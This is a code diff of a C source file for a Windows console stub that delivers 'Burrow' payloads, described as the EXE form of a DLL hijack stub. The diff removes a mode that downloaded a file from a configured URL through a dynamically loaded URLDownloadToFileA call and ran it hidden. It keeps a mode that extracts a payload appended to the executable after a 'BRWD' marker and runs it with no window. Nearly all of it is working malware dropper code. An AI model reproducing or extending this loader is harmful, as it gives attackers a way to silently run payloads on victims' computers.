@@ -2,14 +2,13 @@
  * exe_main.c — Minimal Windows console EXE stub for Burrow payload delivery.
  *
  * This is the standalone EXE equivalent of the DLL hijack stub. It reads its
- * own file, scans the last 4KB for the BRWD config marker, and either
- * downloads or extracts+executes the embedded payload.
+ * own file, scans the last 4KB for the BRWD config marker, and
+ * extracts+executes the embedded payload.
  *
- * Compiled with: x86_64-w64-mingw32-gcc -s -O2 -o burrow_template.exe exe_main.c -lurlmon -lkernel32
+ * Compiled with: x86_64-w64-mingw32-gcc -s -O2 -o burrow_template.exe exe_main.c -lkernel32
  *
- * Config format (appended to EXE): same as DLL stub:
+ * Config format (appended to EXE):
  *   BRWD (4 bytes) + mode (1 byte) + payload
- *   mode 0x01: download — uint16_le URL length + URL string
  *   mode 0x02: embedded — uint32_le data length + raw bytes
  */
 
@@ -18,7 +17,6 @@
 
 #define CONFIG_MAGIC     "BRWD"
 #define CONFIG_MAGIC_LEN 4
-#define MODE_DOWNLOAD    0x01
 #define MODE_EMBEDDED    0x02
 
 static char gModulePath[MAX_PATH];
@@ -61,17 +59,13 @@ static int FindConfig(void) {
 int main(void) {
     int cfgOff;
     unsigned char mode;
-    unsigned short urlLen;
     unsigned int embLen;
-    char url[640];
     char tmpPath[MAX_PATH];
     char cmdLine[1200];
     HANDLE hFile;
     DWORD written;
     STARTUPINFOA si;
     PROCESS_INFORMATION pi;
-    HRESULT (WINAPI *pDownload)(LPUNKNOWN,LPCSTR,LPCSTR,DWORD,LPBINDSTATUSCALLBACK);
-
     GetModuleFileNameA(NULL, gModulePath, MAX_PATH);
 
     cfgOff = FindConfig();
@@ -79,34 +73,7 @@ int main(void) {
 
     mode = (unsigned char)gConfigBuf[cfgOff + CONFIG_MAGIC_LEN];
 
-    if (mode == MODE_DOWNLOAD) {
-        urlLen = *(unsigned short *)(gConfigBuf + cfgOff + CONFIG_MAGIC_LEN + 1);
-        if (urlLen > sizeof(url) - 1) return 1;
-        memcpy(url, gConfigBuf + cfgOff + CONFIG_MAGIC_LEN + 3, urlLen);
-        url[urlLen] = '\0';
-
-        HMODULE hUrlmon = LoadLibraryA("urlmon.dll");
-        if (!hUrlmon) return 1;
-
-        pDownload = (void *)GetProcAddress(hUrlmon, "URLDownloadToFileA");
-        if (!pDownload) return 1;
-
-        GetTempPathA(MAX_PATH, tmpPath);
-        strcat(tmpPath, "bs.exe");
-
-        if (pDownload(NULL, url, tmpPath, 0, NULL) != S_OK) return 1;
-
-        snprintf(cmdLine, sizeof(cmdLine), "\"%s\"", tmpPath);
-        ZeroMemory(&si, sizeof(si));
-        si.cb = sizeof(si);
-        si.dwFlags = STARTF_USESHOWWINDOW;
-        si.wShowWindow = SW_HIDE;
-        CreateProcessA(NULL, cmdLine, NULL, NULL, FALSE,
-                        CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
-        CloseHandle(pi.hProcess);
-        CloseHandle(pi.hThread);
-
-    } else if (mode == MODE_EMBEDDED) {
+    if (mode == MODE_EMBEDDED) {
         embLen = *(unsigned int *)(gConfigBuf + cfgOff + CONFIG_MAGIC_LEN + 1);
         if (embLen > 8*1024*1024) return 1;
 
@@ -128,6 +95,8 @@ int main(void) {
                         CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
         CloseHandle(pi.hProcess);
         CloseHandle(pi.hThread);
+    } else {
+        return 1;
     }
 
     return 0;
